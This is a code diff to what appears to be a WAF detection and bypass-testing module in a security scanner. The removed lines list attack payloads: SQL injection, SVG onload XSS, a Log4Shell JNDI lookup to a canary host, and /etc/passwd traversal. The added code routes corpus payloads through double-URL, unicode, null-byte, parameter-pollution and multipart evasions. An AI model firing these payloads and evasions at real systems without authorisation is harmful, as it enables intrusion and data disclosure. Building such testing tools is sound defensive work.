@@ -1,3 +1,4 @@
+import { WAF_ENCODERS, WAF_PAYLOADS } from '../lib/payload-corpus.js';
 import {
   type LogFn,
   type Target,
@@ -31,12 +32,11 @@ const SIGNATURES: WafSignature[] = [
   { name: 'Azure Front Door', headers: ['x-azure-ref', 'x-fd-int-roxy-purgeid'], cookies: ['ARRAffinity', 'ARRAffinitySameSite'], body: ['Azure Front Door', 'Request blocked'] },
 ];
 
-const PAYLOADS = [
-  { name: 'SQL injection', value: "' OR '1'='1", sql: true },
-  { name: 'Cross-site scripting', value: '<svg/onload=alert(1)>', xss: true },
-  { name: 'Log4Shell / JNDI', value: '${jndi:ldap://authunt-canary.example/a}' },
-  { name: 'Path traversal', value: '../../../../etc/passwd' },
-];
+// Evidence markers for the payload families. A variant only becomes a HIGH
+// finding when the application (not the block page) shows the marker.
+const TRAVERSAL_EVIDENCE = /root:x:0:0:|\[(?:extensions|fonts|mci)\]/i;
+const XSS_EVIDENCE = /AUTHUNTXSS/i;
+const COMMAND_EVIDENCE = /AUTHUNTCMD/i;
 
 function detectPassive(res: HttpResponse | null): string[] {
   if (!res) return [];
@@ -89,7 +89,7 @@ export async function runWafDetection(target: Target, log: LogFn, opt: Record<st
   let blockedCount = 0;
   let bypassCandidates = 0;
 
-  for (const payload of PAYLOADS) {
+  for (const payload of WAF_PAYLOADS) {
     if (Date.now() >= deadline) {
       log(`[INFO] Time budget reached; remaining WAF payloads were skipped.`);
       break;
@@ -117,13 +117,19 @@ export async function runWafDetection(target: Target, log: LogFn, opt: Record<st
     }
 
     // Only test evasions against a rule that actually blocked us. The operator
-    // picks the primary evasion, and we always include one mutation variant so
+    // picks the primary evasion; we always add a second, different mutation so
     // a single generic rule is not mistaken for a bypass.
     const encoding = String(opt.encoding || 'double');
     const variants: Array<{ name: string; res: HttpResponse | null }> = [];
     const queryUrl = (value: string) => `${target.origin}${target.path}${target.path.includes('?') ? '&' : '?'}waf_test=${value}`;
+    const encoderFor = (id: string) => WAF_ENCODERS.find(entry => entry.name.toLowerCase().includes(id));
 
-    if (encoding === 'json') {
+    const primary = encoding === 'json'
+      ? null
+      : encoderFor(encoding === 'double' ? 'double URL' : encoding === 'unicode' ? 'unicode' : encoding === 'null' ? 'null-byte' : 'double URL')
+        || WAF_ENCODERS[0];
+
+    if (!primary) {
       variants.push({
         name: 'JSON body encapsulation',
         res: await request(target.url.toString(), {
@@ -133,20 +139,25 @@ export async function runWafDetection(target: Target, log: LogFn, opt: Record<st
           body: JSON.stringify({ waf_test: payload.value, nested: { value: payload.value } }),
         }),
       });
-    } else if (encoding === 'unicode') {
-      const unicode = payload.value.replace(/[<>'"()]/g, char => `%u${char.charCodeAt(0).toString(16).padStart(4, '0')}`);
-      variants.push({ name: 'unicode obfuscation', res: await request(queryUrl(unicode), { timeoutMs: 5000 }) });
-    } else if (encoding === 'null') {
-      variants.push({ name: 'null-byte encapsulation', res: await request(queryUrl(`${encodeURIComponent(payload.value)}%00`), { timeoutMs: 5000 }) });
     } else {
-      const doubleEncoded = encodeURIComponent(encodeURIComponent(payload.value));
-      variants.push({ name: 'double URL encoding', res: await request(queryUrl(doubleEncoded), { timeoutMs: 5000 }) });
+      variants.push({ name: primary.name, res: await request(queryUrl(primary.encode(payload.value, payload.kind)), { timeoutMs: 5000 }) });
     }
 
+    // Always include a second, independent mutation. Parameter pollution and
+    // multipart encapsulation exercise different parser layers.
+    const secondary = WAF_ENCODERS.find(entry => entry !== primary && entry.name !== primary?.name);
+    if (secondary) {
+      variants.push({ name: secondary.name, res: await request(queryUrl(secondary.encode(payload.value, payload.kind)), { timeoutMs: 5000 }) });
+    }
     variants.push({ name: 'parameter pollution', res: await request(appendQuery(appendQuery(target.url.toString(), 'waf_test', '1'), 'waf_test', payload.value), { timeoutMs: 5000 }) });
     variants.push({
-      name: 'case/comment mutation',
-      res: await request(appendQuery(target.url.toString(), 'waf_test', payload.sql ? "'/**/OR/**/'1'='1" : payload.value.replace(/script/gi, 'ScRiPt')), { timeoutMs: 5000 }),
+      name: 'multipart body encapsulation',
+      res: await request(target.url.toString(), {
+        method: 'POST',
+        timeoutMs: 5000,
+        headers: { 'Content-Type': 'multipart/form-data; boundary=authuntboundary' },
+        body: `--authuntboundary\r\nContent-Disposition: form-data; name="waf_test"\r\n\r\n${payload.value}\r\n--authuntboundary--\r\n`,
+      }),
     });
 
     for (const variant of variants) {
@@ -162,10 +173,15 @@ export async function runWafDetection(target: Target, log: LogFn, opt: Record<st
       }
 
       bypassCandidates++;
-      if (payload.sql && looksLikeSqlError(variant.res.body)) {
+      const body = variant.res.body || '';
+      if (payload.kind === 'sql' && looksLikeSqlError(body)) {
         log(`[HIGH] WAF rule bypassed and SQL error disclosed via ${variant.name} (${payload.name}) | ${describeResponse(variant.res)}`);
-      } else if (payload.xss && variant.res.body.includes(payload.value)) {
-        log(`[HIGH] WAF rule bypassed and payload reflected unescaped via ${variant.name} (${payload.name}) | ${describeResponse(variant.res)}`);
+      } else if (payload.kind === 'xss' && XSS_EVIDENCE.test(body)) {
+        log(`[HIGH] WAF rule bypassed and the XSS canary was reflected via ${variant.name} (${payload.name}) | ${describeResponse(variant.res)}`);
+      } else if (payload.kind === 'traversal' && TRAVERSAL_EVIDENCE.test(body)) {
+        log(`[HIGH] WAF rule bypassed and file content was returned via ${variant.name} (${payload.name}) | ${describeResponse(variant.res)}`);
+      } else if (payload.kind === 'command' && COMMAND_EVIDENCE.test(body)) {
+        log(`[HIGH] WAF rule bypassed and command output was returned via ${variant.name} (${payload.name}) | ${describeResponse(variant.res)}`);
       } else {
         log(`[MEDIUM] WAF rule bypass candidate via ${variant.name}: the request reached the application instead of the block page (${payload.name}) | ${describeResponse(variant.res)}`);
       }
